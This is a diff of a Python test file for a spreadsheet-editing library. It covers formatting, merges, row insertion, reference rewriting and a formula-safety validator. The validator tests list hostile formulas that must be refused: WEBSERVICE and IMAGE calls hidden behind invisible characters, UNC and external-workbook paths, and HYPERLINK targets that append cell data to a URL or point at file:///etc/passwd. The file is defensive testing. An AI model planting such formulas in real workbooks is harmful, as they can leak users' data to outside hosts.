@@ -172,7 +172,7 @@ def test_format_changes_only_the_named_properties():
         assert side.style == "thin" and side.color.rgb == "FF0000FF"
 
 
-def test_whole_columns_format_the_used_part_and_widths_the_dimension():
+def test_whole_columns_format_the_used_part_and_widths_the_dimension(tmp_path):
     """``B:B`` formats B1 to the last used row and no further; ``column_width`` is the
     dimension, stored as Excel stores a width typed in characters (30 is 215 px).
     MUTATION: apply column_width to the first column only - red."""
@@ -182,44 +182,35 @@ def test_whole_columns_format_the_used_part_and_widths_the_dimension():
     ws = _book(edit.data).active
     assert ws["B4"].font.b and ws["C1"].font.b and not ws["A1"].font.b
     assert (5, 2) not in ws._cells
-    assert ws.column_dimensions["B"].width == ws.column_dimensions["C"].width == 30.7109375
+    group = ws.column_dimensions["B"]
+    assert (group.min, group.max, group.width) == (2, 3, 30.7109375)
     assert ws.row_dimensions[2].height == 30
-    target = io.BytesIO(edit.data)
-    model = vaf.read_workbook(_tmp_book(edit.data))
+    model = vaf.read_workbook(_write(tmp_path, edit.data))
     assert [c.width_px for c in model.sheet.columns[1:3]] == [215, 215]
-    del target
 
 
-def _tmp_book(data: bytes) -> Path:
-    import tempfile
-    folder = Path(tempfile.mkdtemp(prefix="vaf-edit-test-"))
-    path = folder / "book.xlsx"
-    path.write_bytes(data)
-    return path
-
-
-def test_merge_keeps_the_top_left_and_unmerge_takes_the_touching_merges():
+def test_merge_keeps_the_top_left_and_unmerge_takes_the_touching_merges(tmp_path):
     edit = _new({"op": "set_values", "start": "A1", "values": [["title", "lost"]]},
                 {"op": "format", "range": "A1:C1", "merge": True})
     ws = _book(edit.data).active
     assert [str(r) for r in ws.merged_cells.ranges] == ["A1:C1"]
     assert ws["A1"].value == "title"
-    assert any("dropped the values of 1 cells" in w for w in edit.warnings)
-    again = vaf.edit_workbook(_tmp_book(edit.data),
+    assert any("dropped the values of 1 cell;" in w for w in edit.warnings)
+    again = vaf.edit_workbook(_write(tmp_path, edit.data),
                               [{"op": "format", "range": "B1", "merge": False}])
     assert not _book(again.data).active.merged_cells.ranges
 
 
 # ---- sheets ---------------------------------------------------------------------------------
 
-def test_add_sheet_and_freeze():
+def test_add_sheet_and_freeze(tmp_path):
     edit = _new({"op": "add_sheet", "name": "Q2", "index": 0},
                 {"op": "set_values", "sheet": "Q2", "start": "A1", "values": [["h"]]},
                 {"op": "freeze", "sheet": "q2", "cell": "B3"})
     wb = _book(edit.data)
     assert wb.sheetnames == ["Q2", "Sheet1"] and edit.sheets == ["Q2", "Sheet1"]
     assert wb["Q2"].freeze_panes == "B3"
-    unfrozen = vaf.edit_workbook(_tmp_book(edit.data),
+    unfrozen = vaf.edit_workbook(_write(tmp_path, edit.data),
                                  [{"op": "freeze", "sheet": "Q2", "cell": "A1"}])
     assert _book(unfrozen.data)["Q2"].freeze_panes is None
 
@@ -267,11 +258,13 @@ def inserted(tmp_path_factory):
     from vaf.core import fair_queue
     with fair_queue._registry_lock:
         before = dict(fair_queue._registry)
-    edit = vaf.edit_workbook(target, [{"op": "insert_rows", "sheet": "Data", "row": 6,
-                                       "count": 2}])
-    with fair_queue._registry_lock:
-        fair_queue._registry.clear()
-        fair_queue._registry.update(before)
+    try:
+        edit = vaf.edit_workbook(target, [{"op": "insert_rows", "sheet": "Data", "row": 6,
+                                           "count": 2}])
+    finally:
+        with fair_queue._registry_lock:
+            fair_queue._registry.clear()
+            fair_queue._registry.update(before)
     return edit, _book(edit.data)
 
 
@@ -427,7 +420,8 @@ def test_future_function_prefix():
 def test_unknown_function_warns():
     edit = _new({"op": "set_values", "start": "A1", "values": [["=MYUDF(1)"]]})
     assert _book(edit.data).active["A1"].value == "=MYUDF(1)"
-    assert edit.warnings == ["Sheet1!A1: unknown function 'MYUDF': Excel may show #NAME?"]
+    assert edit.warnings == ["Sheet1!A1: unknown function 'MYUDF': Excel may show #NAME? "
+                             "(function names are written in English: SUM, not SUMME)"]
 
 
 # ---- rewrite_references, by example (the fuzz test holds the rule) ---------------------------
@@ -516,6 +510,8 @@ def test_malformed_list_starts_no_worker(tmp_path, monkeypatch):
     started = []
     monkeypatch.setattr(workbook_pool, "_Worker",
                         lambda *a, **k: started.append(1) or pytest.fail("worker started"))
+    monkeypatch.setattr(workbook_pool, "edit_package",
+                        lambda *a, **k: started.append(2) or pytest.fail("edit dispatched"))
     target = _write(tmp_path, saved(openpyxl.Workbook()))
     for bad in ([], [{}], "ops", [{"op": "format", "range": "A1"}],
                 [{"op": "set_values", "start": "A1", "values": [["=SUM("]]}]):
@@ -574,7 +570,7 @@ def test_oversized_save_refused(tmp_path):
 # ---- AC 11: out of protocol --------------------------------------------------------------------
 
 def _good_answer():
-    return {"sheets": ["Sheet1"], "changes": ["set_values: wrote 1 cells"],
+    return {"sheets": ["Sheet1"], "changes": ["set_values: wrote 1 cell"],
             "formula_cells": [], "formula_count": 0, "lost": [], "warnings": [],
             "readback": "", "size": 5, "source_format": "xlsx"}
 
@@ -816,3 +812,289 @@ def test_check_operations_bounds():
     with pytest.raises(WorkbookOperationError):
         check_operations([{"op": "set_values", "start": "A1", "values": deep}])
     json.dumps([1])
+
+
+# ---- review round 1 -------------------------------------------------------------------------
+
+@pytest.mark.parametrize("formula, why", [
+    # A hidden character inside a function's token hid the function from the name check;
+    # LibreOffice reads =<TAB>_xlfn.WEBSERVICE(...) as the network function.
+    ('=\tIMAGE("u")', "U\\+0009"),
+    ('=\t_xlfn.WEBSERVICE("http://127.0.0.1:9/x")', "U\\+0009"),
+    ("=1+\u00a0IMAGE(1)", "U\\+00A0"),
+    ("=\u3000IMAGE(1)", "U\\+3000"),
+    ("=\u200bIMAGE(1)", "U\\+200B"),
+    ("=IMAGE\r(1)", "U\\+000D"),
+    # Every qualifier of an operand, and a function call's own qualifier.
+    ("=[1]!f(1)", "another sheet or workbook"),
+    ("='C:\\x\\[b.xlsx]S'!foo(1)", "another sheet or workbook"),
+    ("='\\\\host\\share\\x.xlam'!f(1)", "another sheet or workbook"),
+    ("=Sheet1!WEBSERVICE(\"u\")", "another sheet or workbook"),
+    ("=Sheet1!A1:'C:\\x\\[b.xlsx]S'!A2", "another workbook"),
+    ("=SUM(A1:'\\\\h\\s\\[a.xlsx]S'!B2)", "another workbook"),
+    ("=A!A1:'/x'!A1", "file path"),
+    ("='C:name'!A1", "file path"),
+    # HYPERLINK: one plain target written as text.
+    ('=HYPERLINK("https://e/?d="&A1,"Open")', "HYPERLINK"),
+    ('=HYPERLINK("\\\\host\\share\\x","click")', "HYPERLINK"),
+    ('=HYPERLINK("file:///etc/passwd")', "HYPERLINK"),
+    ("=HYPERLINK(A1)", "HYPERLINK"),
+    # ";" between arguments: LibreOffice shows Err:508 and Excel repairs the file.
+    ("=SUM(A1;A2)", "commas and English function names"),
+    ('=IF(A1>1;"a";"b")', "commas and English function names"),
+    # The tokenizer reads these without complaint; Excel repairs them.
+    ("==1", "where a value belongs"),
+    ("=1==2", "where a value belongs"),
+    ("=(=1)", "where a value belongs"),
+    ("=A2#", "not valid"),
+])
+def test_review_formula_policy(formula, why):
+    """MUTATION: drop the hidden-character check - red (the whitespace rows); check only the
+    first qualifier - red (the second-qualifier rows); drop the function-qualifier check -
+    red; drop the HYPERLINK check - red; drop the ";" check - red."""
+    with pytest.raises(WorkbookOperationError, match=why):
+        check_operations([{"op": "set_values", "start": "A1", "values": [[formula]]}])
+
+
+@pytest.mark.parametrize("formula", [
+    '=HYPERLINK("https://example.org/report","Report")', '=HYPERLINK("mailto:a@b.c")',
+    '=HYPERLINK("#Data!A1","Go")', "={1;2;3}", '="a\tb"&"\u00a0"', "=SUM(A1,\n  A2)",
+    "=1+-2", "=1*(+2)", "=5%*2", "=1<=2", "=A1:A2 B1:B2"])
+def test_review_formulas_that_pass(formula):
+    check_operations([{"op": "set_values", "start": "A1", "values": [[formula]]}])
+
+
+def test_rewrite_keeps_whitespace_runs():
+    """openpyxl's tokenizer keeps one character of a run of spaces; the rewrite works on the
+    text's own spans, so a formula with two spaces is still rewritten. MUTATION: rebuild from
+    the token values - red."""
+    assert rewrite_references("=Data!B7  +1", "X", rename=("Data", "Q")) == "=Q!B7  +1"
+    assert rewrite_references("=SUM(A1,\n   B7)", "S", insert=("S", 5, 2)) == \
+        "=SUM(A1,\n   B9)"
+
+
+def test_rewrite_moves_a_range_qualified_at_both_ends():
+    assert rewrite_references("=SUM(Data!A1:Data!B5)", "X", insert=("Data", 3, 2)) == \
+        "=SUM(Data!A1:Data!B7)"
+    assert rewrite_references("=Data!A1:data!B5", "X", rename=("Data", "Data 2")) == \
+        "='Data 2'!A1:'Data 2'!B5"
+
+
+def test_rewrite_renames_a_3d_end():
+    assert rewrite_references("=SUM(Sheet1:Data!A1)", "X", rename=("Data", "Q 1")) == \
+        "=SUM('Sheet1:Q 1'!A1)"
+
+
+def test_a_3d_reference_left_on_insert_is_named(tmp_path):
+    """MUTATION: drop the note - red."""
+    edit = _new({"op": "add_sheet", "name": "Data"},
+                {"op": "set_values", "start": "A1", "values": [["=SUM(Sheet1:Data!B9)"]]},
+                {"op": "insert_rows", "sheet": "Data", "row": 2})
+    assert any("the 3D reference" in w and "was left as it is" in w for w in edit.warnings)
+
+
+def test_a_case_only_rename_keeps_the_name(tmp_path):
+    """Data -> DATA: openpyxl's title setter would answer DATA1 while the formulas point at
+    DATA. MUTATION: set the title directly - red."""
+    target = _write(tmp_path, _measured())
+    edit = vaf.edit_workbook(target, [{"op": "rename_sheet", "sheet": "Data", "name": "DATA"}])
+    wb = _book(edit.data)
+    assert wb.sheetnames == ["DATA", "Other"]
+    assert wb["Other"]["A1"].value == "=DATA!B11+DATA!B6"
+
+
+@pytest.mark.parametrize("op", [
+    {"op": "set_values", "start": "A1", "values": [[10 ** 400]]},
+    {"op": "format", "range": "A1", "font_size": 10 ** 400},
+    {"op": "set_values", "start": "A1", "values": [[-(10 ** 309)]]}])
+def test_a_huge_number_is_an_operation_error(op):
+    """A 401-digit int overflowed math.isfinite with OverflowError. MUTATION: compare with
+    math.isfinite again - red."""
+    with pytest.raises(WorkbookOperationError):
+        check_operations([op])
+
+
+@pytest.mark.parametrize("fmt, ok", [('0.00 "€', False), ("0.00\\", False),
+                                     ("0;0;0;@;0", False), ('#,##0.00 "€"', True),
+                                     ("[Red]0;-0", True)])
+def test_number_format_must_be_readable(fmt, ok):
+    """MUTATION: check only the length - red."""
+    op = [{"op": "format", "range": "A1", "number_format": fmt}]
+    if ok:
+        check_operations(op)
+    else:
+        with pytest.raises(WorkbookOperationError, match="number_format"):
+            check_operations(op)
+
+
+def _grouped(tmp_path) -> Path:
+    from openpyxl.worksheet.dimensions import ColumnDimension
+    wb = openpyxl.Workbook()
+    ws = wb.active
+    ws["A1"], ws["D1"] = "a", "d"
+    ws.column_dimensions["A"] = ColumnDimension(ws, index="A", min=1, max=3, width=10)
+    return _write(tmp_path, saved(wb), "grouped.xlsx")
+
+
+def _cols(data: bytes) -> list:
+    import re
+    with zipfile.ZipFile(io.BytesIO(data)) as zf:
+        sheet = zf.read("xl/worksheets/sheet1.xml").decode()
+    out = []
+    for col in re.findall(r"<col [^>]*/>", sheet):
+        attrs = dict(re.findall(r'(\w+)="([^"]*)"', col))
+        out.append((int(attrs["min"]), int(attrs["max"]), float(attrs.get("width", 0))))
+    return sorted(out)
+
+
+def test_a_width_inside_a_column_group_splits_it(tmp_path):
+    """A file keeps neighbouring columns of one width as one <col min max>. A width for one
+    of them splits the group; the others keep theirs and no two <col> overlap (Excel
+    repairs overlapping ones). MUTATION: take ws.column_dimensions[letter] again - red."""
+    target = _grouped(tmp_path)
+    edit = vaf.edit_workbook(target, [{"op": "format", "range": "B:B", "column_width": 25}])
+    assert _cols(edit.data) == [(1, 1, 10.0), (2, 2, 25.7109375), (3, 3, 10.0)]
+    again = vaf.edit_workbook(_write(tmp_path, edit.data, "again.xlsx"),
+                              [{"op": "format", "range": "A:C", "column_width": 12}])
+    assert _cols(again.data) == [(1, 1, 12.7109375), (2, 2, 12.7109375), (3, 3, 12.7109375)]
+    whole = vaf.edit_workbook(target, [{"op": "format", "range": "A:D", "column_width": 5}])
+    widths = _cols(whole.data)
+    assert all(a[1] < b[0] for a, b in zip(widths, widths[1:]))
+    assert {w for *_r, w in widths} == {5.7109375} and widths[0][0] == 1 and widths[-1][1] == 4
+
+
+def test_freeze_stays_when_rows_go_in_at_its_first_scrolling_row(tmp_path):
+    """Rows inserted before the first scrolling row (4 under a freeze at A4) leave rows 1-3
+    frozen, as in Excel. MUTATION: move the freeze at row == its first row - red."""
+    target = _write(tmp_path, _measured())
+    edit = vaf.edit_workbook(target, [{"op": "insert_rows", "sheet": "Data", "row": 4}])
+    assert _book(edit.data)["Data"].freeze_panes == "A4"
+    edit = vaf.edit_workbook(target, [{"op": "insert_rows", "sheet": "Data", "row": 3}])
+    assert _book(edit.data)["Data"].freeze_panes == "A5"
+
+
+def test_a_rewritten_array_formula_is_listed(tmp_path):
+    """MUTATION: drop applied.formula in the array branch - red."""
+    from openpyxl.worksheet.formula import ArrayFormula
+    wb = openpyxl.Workbook()
+    ws = wb.active
+    for r in range(1, 4):
+        ws.cell(r, 1, r)
+    ws["C5"] = ArrayFormula("C5:C7", "=A1:A3*2")
+    target = _write(tmp_path, saved(wb))
+    edit = vaf.edit_workbook(target, [{"op": "insert_rows", "row": 1}])
+    assert "Sheet!C6" in edit.formula_cells
+    cell = _book(edit.data).active["C6"].value
+    assert (cell.ref, cell.text) == ("C6:C8", "=A2:A4*2")
+
+
+@pytest.mark.parametrize("ops", [
+    [{"op": "format", "range": "A1:Z5000", "merge": True}],
+    [{"op": "set_values", "start": "A1", "values": [["x"]]},
+     {"op": "format", "range": "A1:Z2", "merge": True},
+     {"op": "insert_rows", "row": 2, "count": 5000}],
+])
+def test_merges_count_against_the_cell_budget(ops):
+    """A merge makes a placeholder for every position, and a merge spanning inserted rows
+    grows by one for each new position. MUTATION: charge neither - red."""
+    with pytest.raises(WorkbookOperationError, match="at most 100,000 cells"):
+        _new(*ops)
+
+
+def test_row_properties_pushed_off_the_sheet_are_dropped():
+    """A height on the last row, data only in A1: the insert drops that row's height rather
+    than moving it to row 1,048,577. MUTATION: move every row dimension - red."""
+    edit = _new({"op": "set_values", "start": "A1", "values": [["x"]]},
+                {"op": "format", "range": "1048576:1048576", "row_height": 30},
+                {"op": "insert_rows", "row": 2, "count": 3})
+    with zipfile.ZipFile(io.BytesIO(edit.data)) as zf:
+        sheet = zf.read("xl/worksheets/sheet1.xml").decode()
+    assert 'r="1048577"' not in sheet and 'r="1048579"' not in sheet
+    assert _book(edit.data).active["A1"].value == "x"
+
+
+def test_insert_moves_internal_hyperlink_destinations(tmp_path):
+    """A link to Data!B7 goes to B9 after two rows before row 6; a link on Data to its own
+    A8 goes to A10; one above the insert and a web link stay. MUTATION: rewrite link
+    destinations only on a rename - red."""
+    from openpyxl.worksheet.hyperlink import Hyperlink
+    wb = openpyxl.Workbook()
+    data = wb.active
+    data.title = "Data"
+    data["A1"].hyperlink = Hyperlink(ref="A1", location="A8")
+    data["A2"].hyperlink = Hyperlink(ref="A2", location="Data!B2")
+    other = wb.create_sheet("Other")
+    other["A1"].hyperlink = Hyperlink(ref="A1", location="Data!B7")
+    other["A2"].hyperlink = "https://example.org/B7"
+    target = _write(tmp_path, saved(wb))
+    edit = vaf.edit_workbook(target, [{"op": "insert_rows", "sheet": "Data", "row": 6,
+                                       "count": 2}])
+    out = _book(edit.data)
+    assert out["Other"]["A1"].hyperlink.location == "Data!B9"
+    assert out["Data"]["A1"].hyperlink.location == "A10"
+    assert out["Data"]["A2"].hyperlink.location == "Data!B2"
+    assert out["Other"]["A2"].hyperlink.target == "https://example.org/B7"
+
+
+def test_the_first_font_change_keeps_the_default_font():
+    """A cell without a style shows the workbook's default font; bold keeps its name and
+    size. MUTATION: start from Font() - red."""
+    edit = _new({"op": "set_values", "start": "A1", "values": [["x"]]},
+                {"op": "format", "range": "A1", "bold": True})
+    font = _book(edit.data).active["A1"].font
+    assert (font.b, font.name, font.sz) == (True, "Calibri", 11)
+
+
+def test_the_readback_holds_no_worksheet(monkeypatch):
+    """The readback's own load starts with no sheet or cell of the edited workbook still
+    referenced. MUTATION: keep `touched` alive - red."""
+    import gc
+    import weakref
+    from vaf.core import workbook_model
+    monkeypatch.setenv("VAF_WORKBOOK_WORKERS", "0")
+    edited, alive = [], []
+    real_apply, real_text = workbook_edit.apply_operations, workbook_model._workbook_text_local
+
+    def applying(wb, operations):
+        edited.extend(weakref.ref(ws) for ws in wb._sheets)
+        return real_apply(wb, operations)
+
+    def counting(*args, **kwargs):
+        gc.collect()
+        alive.append(sum(1 for ref in edited if ref() is not None))
+        return real_text(*args, **kwargs)
+
+    monkeypatch.setattr(workbook_edit, "apply_operations", applying)
+    monkeypatch.setattr(workbook_model, "_workbook_text_local", counting)
+    _new({"op": "set_values", "start": "A1", "values": [["x"]]})
+    assert alive == [0]
+
+
+def test_the_continuation_line_gets_room():
+    """31 rows that fill the budget leave no room for the line: the last rows give way and
+    the line names the first of them. MUTATION: drop the line when it does not fit - red."""
+    from vaf.core.workbook_model import TEXT_FRAMING
+    head = TEXT_FRAMING + "\n--- \"S\" rows 1-31 of 40 ---"
+    rows = [f"{n} | " + "x" * 50 for n in range(1, 32)]
+    text = "\n".join([head] + rows)
+    out = workbook_edit._continued(text, ("S", 31, 40), len(text) + 20)
+    assert len(out) <= len(text) + 20
+    last = out.splitlines()[-1]
+    shown = [int(line.split(" | ")[0]) for line in out.splitlines() if line[:1].isdigit()]
+    assert last.startswith(f"[Rows {shown[-1] + 1}-40 of \"S\" not shown.")
+    assert f"start_line={shown[-1] + 1}." in last
+
+
+def test_change_lines_count_in_the_singular():
+    edit = _new({"op": "set_values", "start": "A1", "values": [["=1+1"]]},
+                {"op": "insert_rows", "row": 1})
+    assert edit.changes == ['set_values: wrote 1 cell in "Sheet1" A1 (1 formula)',
+                            'insert_rows: inserted 1 row before row 1 of "Sheet1"; moved '
+                            '1 cell and rewrote 0 references']
+
+
+def test_base_name_ignores_hidden_characters():
+    """The name check's own defence, behind the refusal of hidden characters: a name is
+    compared without whitespace and invisible characters."""
+    assert workbook_edit._base_name("\tWEBSERVICE") == "WEBSERVICE"
+    assert workbook_edit._base_name("\u200b_xlfn.\u00a0IMAGE") == "IMAGE"
